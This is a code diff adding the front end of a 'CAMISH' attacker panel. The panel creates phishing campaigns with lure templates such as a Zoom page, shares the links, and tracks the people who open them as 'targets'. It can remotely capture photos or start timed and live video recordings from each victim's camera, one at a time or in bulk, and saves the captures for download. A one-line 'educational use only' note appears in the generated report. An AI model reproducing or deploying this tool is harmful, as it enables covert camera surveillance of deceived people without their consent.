+      ${c.note ? `<div style="font-size:.68rem;color:var(--muted);font-style:italic;">"${esc(c.note)}"</div>` : ''}
+      <div class="c-actions">
+        <button class="btn xs danger" onclick="event.stopPropagation();campCapture('${slug}')">📸 Capture All</button>
+        ${c.status==='active'
+          ? `<button class="btn xs amber" onclick="event.stopPropagation();campStatus('${slug}','paused')">⏸ Pause</button>`
+          : `<button class="btn xs success" onclick="event.stopPropagation();campStatus('${slug}','active')">▶ Activate</button>`}
+        <button class="btn xs" onclick="event.stopPropagation();cp('${esc(fullUrl)}',this)">🔗 Copy Link</button>
+        <button class="btn xs danger" onclick="event.stopPropagation();delCamp('${slug}')">🗑</button>
+      </div>
+    </div>`;
+}
+
+function emptyCampaigns() {
+  if(!Object.keys(campaigns).length && !document.getElementById('c-empty')) {
+    const g=document.getElementById('c-grid');
+    g.innerHTML='<div class="empty" id="c-empty" style="grid-column:1/-1"><span class="ei">🎯</span>No campaigns yet.</div>';
+  }
+}
+
+// ── Create campaign ──────────────────────────────────────────────────────────
+function openCreate() {
+  ['f-name','f-slug','f-note','f-puburl'].forEach(id=>{const e=document.getElementById(id);if(e)e.value='';});
+  document.getElementById('f-tmpl').value='zoom';
+  document.getElementById('f-slug-hint').textContent='Letters, numbers, dashes — 3 to 60 chars';
+  document.getElementById('f-slug-hint').className='fhint dim';
+  document.getElementById('modal').classList.remove('hidden');
+  setTimeout(()=>document.getElementById('f-name').focus(),70);
+}
+function closeCreate(){ document.getElementById('modal').classList.add('hidden'); }
+
+function slugHint() {
+  const slug  = document.getElementById('f-slug').value.trim().toLowerCase();
+  const pubUrl = document.getElementById('f-puburl').value.trim().replace(/\/$/,'');
+  const hint  = document.getElementById('f-slug-hint');
+  if(!slug){ hint.textContent='Letters, numbers, dashes — 3 to 60 chars'; hint.className='fhint dim'; return; }
+  if(!/^[a-zA-Z0-9_-]{3,60}$/.test(slug)){ hint.textContent='✕ 3–60 chars, letters/numbers/- only'; hint.className='fhint err'; return; }
+  if(campaigns[slug]){ hint.textContent='✕ "'+slug+'" already exists'; hint.className='fhint err'; return; }
+  const base = (pubUrl || (location.protocol+'//'+location.host)).replace(/\/$/,'');
+  hint.textContent='✓ '+base+'/'+slug;
+  hint.className='fhint ok';
+}
+
+async function createCampaign() {
+  const name     = document.getElementById('f-name').value.trim();
+  const slug     = document.getElementById('f-slug').value.trim().toLowerCase();
+  const template = document.getElementById('f-tmpl').value;
+  const note     = document.getElementById('f-note').value.trim();
+  const pubUrl   = document.getElementById('f-puburl').value.trim().replace(/\/$/,'');
+
+  if(!slug){ toast('⚠ Slug required','danger'); return; }
+  if(!/^[a-zA-Z0-9_-]{3,60}$/.test(slug)){ toast('⚠ Invalid slug','danger'); return; }
+  if(campaigns[slug]){ toast('⚠ "'+slug+'" already exists','danger'); return; }
+
+  const res  = await fetch('/api/campaigns',{
+    method:'POST',headers:{'Content-Type':'application/json','X-Attacker-Token':TOKEN},
+    body:JSON.stringify({name:name||slug,slug,template,note,puburl:pubUrl}),
+  });
+  const data = await res.json();
+  if(!res.ok){ toast('⚠ '+data.error,'danger'); return; }
+  closeCreate();
+  toast('✓ Campaign created: /'+slug,'ok');
+}
+
+async function campStatus(slug,status) {
+  const res=await fetch('/api/campaigns/'+slug,{method:'PATCH',headers:{'Content-Type':'application/json','X-Attacker-Token':TOKEN},body:JSON.stringify({status})});
+  const d=await res.json(); campaigns[slug]=d; drawCampaign(slug);
+}
+async function delCamp(slug) {
+  if(!confirm('Delete "'+campaigns[slug]?.name+'"?')) return;
+  await fetch('/api/campaigns/'+slug,{method:'DELETE',headers:{'X-Attacker-Token':TOKEN}});
+}
+function campCapture(slug) {
+  const sids=Object.entries(targets).filter(([,t])=>t.slug===slug).map(([s])=>s);
+  if(!sids.length){ toast('No live targets in "'+campaigns[slug]?.name+'"',''); return; }
+  sids.forEach(s=>socket.emit('cmd_capture_photo',{sid:s}));
+  toast('📸 Capture → '+campaigns[slug]?.name+' ('+sids.length+')','danger');
+}
+
+// ── Recording mode ───────────────────────────────────────────────────────────
+function setMode(m) {
+  recMode=m;
+  document.getElementById('mt-timed').classList.toggle('on',m==='timed');
+  document.getElementById('mt-live').classList.toggle('on',m==='live');
+  document.getElementById('dur-row').style.display=m==='timed'?'flex':'none';
+}
+
+function getDur() {
+  const v=parseInt(document.getElementById('dur-val').value)||10;
+  const u=parseInt(document.getElementById('dur-unit').value)||1;
+  return v*u;
+}
+
+function allCapture() {
+  const sids=Object.keys(targets);
+  if(!sids.length){ toast('No targets connected',''); return; }
+  sids.forEach(s=>socket.emit('cmd_capture_photo',{sid:s}));
+  toast('📸 Capture → all ('+sids.length+')','danger');
+}
+
+function allRecord() {
+  const sids=Object.keys(targets);
+  if(!sids.length){ toast('No targets connected',''); return; }
+  if(recMode==='live') {
+    sids.forEach(s=>socket.emit('cmd_start_recording',{sid:s,duration:0,live:true}));
+    startAllTimer();
+    sids.forEach(s=>{recSids.add(s);drawTarget(s);});
+    toast('🔴 Live stream → all ('+sids.length+')','danger');
+  } else {
+    const dur=getDur();
+    sids.forEach(s=>socket.emit('cmd_start_recording',{sid:s,duration:dur,live:false}));
+    sids.forEach(s=>{recSids.add(s);drawTarget(s);});
+    toast('⏺ '+dur+'s → all ('+sids.length+')','');
+    setTimeout(()=>{ sids.forEach(s=>{recSids.delete(s);if(targets[s])drawTarget(s);}); },dur*1000+1500);
+  }
+}
+
+function allStop() {
+  Object.keys(targets).forEach(s=>socket.emit('cmd_stop_recording',{sid:s}));
+  stopAllTimer();
+  Object.keys(targets).forEach(s=>{recSids.delete(s);if(targets[s])drawTarget(s);});
+  toast('⏹ Stopped all','');
+}
+
+function startAllTimer() {
+  liveOn=true; liveSec=0;
+  document.getElementById('all-rec').style.display='none';
+  document.getElementById('all-stop').style.display='';
+  liveInt=setInterval(()=>{
+    liveSec++;
+    const m=String(Math.floor(liveSec/60)).padStart(2,'0');
+    const s=String(liveSec%60).padStart(2,'0');
+    document.getElementById('all-timer').textContent=m+':'+s;
+  },1000);
+}
+function stopAllTimer() {
+  liveOn=false; clearInterval(liveInt);
+  document.getElementById('all-timer').textContent='';
+  document.getElementById('all-rec').style.display='';
+  document.getElementById('all-stop').style.display='none';
+}
+
+// ── Target rendering ─────────────────────────────────────────────────────────
+function drawTarget(sid) {
+  const t=targets[sid];
+  if(!t) return;
+  document.getElementById('t-empty')?.remove();
+
+  // Ensure campaign group exists
+  const gid='tg-'+t.slug;
+  if(!document.getElementById(gid)) {
+    const c=campaigns[t.slug]||{name:t.slug};
+    const g=document.createElement('div');
+    g.id=gid; g.className='tg';
+    g.innerHTML=`
+      <div class="tg-head">
+        <div class="tg-title">
+          🎯 ${esc(c.name||t.slug)}
+          <span class="tg-sub" id="tg-sub-${t.slug}">0 online</span>
+        </div>
+        <div class="tg-controls">
+          <button class="btn xs danger" onclick="campCapture('${t.slug}')">📸 All</button>
+          <button class="btn xs amber"  id="tg-rec-${t.slug}"  onclick="campRecord('${t.slug}')">⏺ Record</button>
+          <button class="btn xs danger" id="tg-stop-${t.slug}" onclick="campStop('${t.slug}')" style="display:none;">⏹ Stop</button>
+          <span class="tg-timer" id="tg-timer-${t.slug}"></span>
+        </div>
+      </div>
+      <div class="tg-grid" id="tg-grid-${t.slug}"></div>`;
+    document.getElementById('tg-wrap').appendChild(g);
+  }
+
+  // Render target card
+  let card=document.getElementById('tc-'+sid);
+  if(!card){
+    card=document.createElement('div');
+    card.id='tc-'+sid;
+    document.getElementById('tg-grid-'+t.slug).appendChild(card);
+  }
+
+  const isRec=recSids.has(sid);
+  const snap = t.lastSnap
+    ? `<img src="${t.lastSnap}" alt=""><div class="t-snap-tag ${isRec?'rec':'new'}">${isRec?'REC':'NEW'}</div>`
+    : (isRec?'<div class="t-snap-tag rec">REC</div>📹':'📷');
+
+  card.className='t-card s-'+(isRec?'recording':t.status);
+  card.innerHTML=`
+    <div class="t-head">
+      <span class="t-alias">${esc(t.alias)}</span>
+      <span class="spill ${isRec?'recording':t.status}"><span class="spd"></span>${isRec?'REC':t.status}</span>
+    </div>
+    <div class="t-body">
+      <div class="t-snap">${snap}</div>
+      <div class="t-meta"><strong>${t.template}</strong> · ${t.captures||0} captures</div>
+      <div class="t-ctrl">
+        <button class="btn xs danger full" onclick="doCapture('${sid}')">📸 Photo</button>
+        ${isRec
+          ? `<button class="btn xs full" onclick="doStop('${sid}')">⏹ Stop</button>`
+          : `<button class="btn xs amber full" onclick="doTimedOrLive('${sid}')">⏺ Record</button>`
+        }
+      </div>
+    </div>`;
+
+  // Update group counter
+  const cnt=Object.values(targets).filter(x=>x.slug===t.slug).length;
+  const sub=document.getElementById('tg-sub-'+t.slug);
+  if(sub) sub.textContent=cnt+' online';
+}
+
+function cleanGroups() {
+  document.querySelectorAll('.tg').forEach(g=>{
+    const grid=g.querySelector('[id^="tg-grid-"]');
+    if(grid&&!grid.children.length) g.remove();
+  });
+  if(!Object.keys(targets).length&&!document.getElementById('t-empty')) {
+    const d=document.createElement('div');
+    d.id='t-empty'; d.className='empty';
+    d.innerHTML='<span class="ei">📱</span>No targets connected.';
+    document.getElementById('tg-wrap').appendChild(d);
+  }
+}
+
+// Per-target commands
+function doCapture(sid) { socket.emit('cmd_capture_photo',{sid}); }
+
+function doTimed(sid) {
+  const dur=getDur();
+  socket.emit('cmd_start_recording',{sid,duration:dur,live:false});
+  recSids.add(sid); drawTarget(sid);
+  toast('⏱ '+dur+'s → '+targets[sid]?.alias,'');
+  setTimeout(()=>{ recSids.delete(sid); if(targets[sid]) drawTarget(sid); },dur*1000+1500);
+}
+function doLive(sid) {
+  socket.emit('cmd_start_recording',{sid,duration:0,live:true});
+  recSids.add(sid); drawTarget(sid);
+  toast('🔴 Live → '+targets[sid]?.alias,'danger');
+}
+function doTimedOrLive(sid) {
+  // Use whichever mode is active in the toolbar
+  if(recMode==='live') doLive(sid);
+  else doTimed(sid);
+}
+function doStop(sid) {
+  socket.emit('cmd_stop_recording',{sid});
+  recSids.delete(sid); if(targets[sid]) drawTarget(sid);
+}
+
+// Per-campaign record/stop
+function campRecord(slug) {
+  // Only send to targets in this campaign — fire per SID
+  const sids = Object.entries(targets).filter(([,t])=>t.slug===slug).map(([s])=>s);
+  if(!sids.length){ toast('No live targets in this campaign',''); return; }
+  if(recMode==='live') {
+    sids.forEach(s=>socket.emit('cmd_start_recording',{sid:s,duration:0,live:true}));
+    sids.forEach(s=>{recSids.add(s);drawTarget(s);});
+    document.getElementById('tg-rec-'+slug).style.display='none';
+    document.getElementById('tg-stop-'+slug).style.display='';
+    toast('🔴 Live → '+campaigns[slug]?.name,'danger');
+  } else {
+    const dur=getDur();
+    sids.forEach(s=>socket.emit('cmd_start_recording',{sid:s,duration:dur,live:false}));
+    sids.forEach(s=>{recSids.add(s);drawTarget(s);});
+    toast('⏺ '+dur+'s → '+campaigns[slug]?.name,'');
+    setTimeout(()=>{
+      sids.forEach(s=>{recSids.delete(s);if(targets[s])drawTarget(s);});
+    },dur*1000+1500);
+  }
+}
+function campStop(slug) {
+  const sids = Object.entries(targets).filter(([,t])=>t.slug===slug).map(([s])=>s);
+  sids.forEach(s=>socket.emit('cmd_stop_recording',{sid:s}));
+  sids.forEach(s=>{recSids.delete(s);if(targets[s])drawTarget(s);});
+  document.getElementById('tg-rec-'+slug).style.display='';
+  document.getElementById('tg-stop-'+slug).style.display='none';
+  toast('⏹ Stopped','');
+}
+
+// ── Captures ─────────────────────────────────────────────────────────────────
+function addPhoto(d) {
+  const g=document.getElementById('photo-g');
+  g.querySelectorAll('.empty').forEach(e=>e.remove());
+  const el=document.createElement('div'); el.className='g-item';
+  const fname = d.fname || 'photo.jpg';
+  // Use server URL for download (much smaller href than base64)
+  const dlUrl = (d.url || '') + '?dl=1';
+  const viewUrl = d.url || d.image;
+  el.innerHTML=`
+    <img src="${d.image}" alt="" style="cursor:zoom-in;" onclick="lbOpen(this.src,'${esc(fname)}')">
+    <div class="g-foot">
+      <div class="g-meta"><strong>${esc(d.alias)}</strong><span>${esc(d.campaign||d.slug)} · ${d.time}</span></div>
+      <div style="display:flex;gap:4px;margin-top:5px;">
+        <button class="btn xs" onclick="lbOpen(this.closest('.g-item').querySelector('img').src,'${esc(fname)}')">🔍 View</button>
+        <a href="${dlUrl}" download="${esc(fname)}" class="btn xs success" style="text-decoration:none;">⬇ Save</a>
+      </div>
+    </div>`;
+  g.insertBefore(el,g.firstChild);
+}
+function addVideo(d) {
+  const g=document.getElementById('video-g');
+  const el=document.createElement('div'); el.className='g-item vid';
+  const dlUrl = d.url + '?dl=1';
+  el.innerHTML=`
+    <video src="${d.url}" controls style="background:#000;"></video>
+    <div class="g-foot">
+      <div class="g-meta"><strong>${esc(d.alias)}</strong><span>${esc(d.campaign||d.slug)} · ${d.time}</span></div>
+      <div style="margin-top:5px;">
+        <a href="${dlUrl}" download="${d.fname||'video.webm'}" class="btn xs success" style="text-decoration:none;">⬇ Download Video</a>
+      </div>
+    </div>`;
+  g.insertBefore(el,g.firstChild);
+}
+
+// ── Stats ─────────────────────────────────────────────────────────────────────
+function stats() {
+  const t=Object.keys(targets).length;
+  const a=Object.values(targets).filter(x=>['active','captured'].includes(x.status)).length;
+  const c=Object.keys(campaigns).length;
+  document.getElementById('sn-t').textContent=t;
+  document.getElementById('sn-a').textContent=a;
+  document.getElementById('sn-c').textContent=c;
+  document.getElementById('ct-c').textContent=c;
+  document.getElementById('ct-t').textContent=t;
+  const cc=document.getElementById('camp-ct'); if(cc) cc.textContent=c;
+}
+
+function setConn(ok) {
+  document.getElementById('cdot').className=ok?'cdot on':'cdot';
+  document.getElementById('clabel').textContent=ok?'Connected':'Disconnected';
+}
+
+// ── Log ───────────────────────────────────────────────────────────────────────
+function addLog(e) {
+  logBuf.push(e);
+  const b=document.getElementById('log-body');
+  const d=document.createElement('div'); d.className='log-line';
+  d.innerHTML=`<span class="lt">${e.time}</span><span class="lk ${e.kind}">${e.kind}</span><span class="ld">${esc(e.detail)}${e.campaign?` <span class="lc">[${e.campaign}]</span>`:''}</span>`;
+  b.appendChild(d); b.scrollTop=b.scrollHeight;
+  if(logBuf.length>600){ logBuf.shift(); b.firstChild?.remove(); }
+}
+function clearLog(){ document.getElementById('log-body').innerHTML=''; logBuf=[]; }
+
+// ── Utilities ─────────────────────────────────────────────────────────────────
+function esc(s){ return String(s||'').replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;').replace(/"/g,'&quot;'); }
+
+function cp(text,el) {
+  const done=()=>{
+    toast('✓ Copied!','ok');
+    const tip=document.createElement('div'); tip.className='ctip'; tip.textContent='Copied!';
+    if(el){ const r=el.getBoundingClientRect(); tip.style.top=(r.top-26+scrollY)+'px'; tip.style.left=(r.left+r.width/2-24+scrollX)+'px'; }
+    else { tip.style.top='60px'; tip.style.left='50%'; tip.style.transform='translateX(-50%)'; }
+    document.body.appendChild(tip); setTimeout(()=>tip.remove(),1200);
+  };
+  if(navigator.clipboard?.writeText) navigator.clipboard.writeText(text).then(done).catch(()=>fbCopy(text,done));
+  else fbCopy(text,done);
+}
+function fbCopy(text,cb){
+  const ta=document.createElement('textarea'); ta.value=text; ta.style.cssText='position:fixed;opacity:0;top:0;left:0;';
+  document.body.appendChild(ta); ta.select();
+  try{document.execCommand('copy');cb();}catch{window.prompt('Copy:',text);}
+  document.body.removeChild(ta);
+}
+
+function flashTab(id){ const el=document.getElementById(id); if(!el) return; el.style.color='var(--red)'; setTimeout(()=>el.style.color='',2000); }
+
+async function clearAll() {
+  if(!confirm('Delete all captured files?')) return;
+  await fetch('/api/delete/all',{method:'DELETE'});
+  document.getElementById('photo-g').innerHTML='<div class="empty" style="grid-column:1/-1"><span class="ei">📷</span>Photos appear here live</div>';
+  document.getElementById('video-g').innerHTML=''; document.getElementById('vid-section').style.display='none';
+  photoCt=0; videoCt=0;
+  ['pc','vc','ct-x','sn-p'].forEach(id=>{const e=document.getElementById(id);if(e)e.textContent='0';});
+  clearLog();
+}
+
+function toast(msg,type='') {
+  const w=document.getElementById('toasts');
+  const d=document.createElement('div'); d.className='toast '+type; d.textContent=msg;
+  w.appendChild(d); setTimeout(()=>d.remove(),3000);
+}
+
+function dlReport() {
+  const now=new Date().toLocaleString();
+  const lines=[
+    '╔════════════════════════════════════════════════════════╗',
+    '║         CAMISH — ATTACKER PANEL SESSION REPORT         ║',
+    '╚════════════════════════════════════════════════════════╝',
+    '','Generated: '+now,
+    '','─── CAMPAIGNS ──────────────────────────────────────────',
+    ...Object.values(campaigns).map(c=>'  ['+c.status+'] '+c.name.padEnd(22)+' /'+c.slug.padEnd(24)+c.template.padEnd(12)+'hits:'+c.hits+' captures:'+c.captures),
+    '','─── TARGETS ────────────────────────────────────────────',
+    ...Object.values(targets).map(t=>'  '+t.alias.padEnd(18)+t.campaign.padEnd(22)+t.template.padEnd(12)+'captures:'+t.captures),
+    '','─── EVENT LOG ──────────────────────────────────────────',
+    ...logBuf.map(e=>'  ['+e.time+'] ['+e.kind.toUpperCase().padEnd(10)+'] '+e.detail+(e.campaign?' ['+e.campaign+']':'')),
+    '','─── ETHICAL NOTE ───────────────────────────────────────',
+    '  Educational use only. Session conducted in a controlled lab environment.',
+    '═══════════════════════════════════════════════════════',
+  ];
+  const blob=new Blob([lines.join('\n')],{type:'text/plain'});
+  const a=Object.assign(document.createElement('a'),{href:URL.createObjectURL(blob),download:'camish-report-'+Date.now()+'.txt'});
+  a.click(); URL.revokeObjectURL(a.href);
+}
+
+document.addEventListener('keydown',e=>{
+  if(e.key==='Escape'){ closeCreate(); lbClose(); }
+  if(e.key==='Enter'&&!document.getElementById('modal').classList.contains('hidden')) createCampaign();
+});
+
+// ── Lightbox ──────────────────────────────────────────────────────────────────
+function lbOpen(src, fname) {
+  const lb = document.getElementById('lb');
+  document.getElementById('lb-img').src = src;
+  document.getElementById('lb-dl').href = src;
+  document.getElementById('lb-dl').download = fname || 'capture.jpg';
+  lb.style.display = 'flex';
+  document.body.style.overflow = 'hidden';
+}
+function lbClose() {
+  document.getElementById('lb').style.display = 'none';
+  document.getElementById('lb-img').src = '';
+  document.body.style.overflow = '';
+}
+</script>
+</body>
+</html>
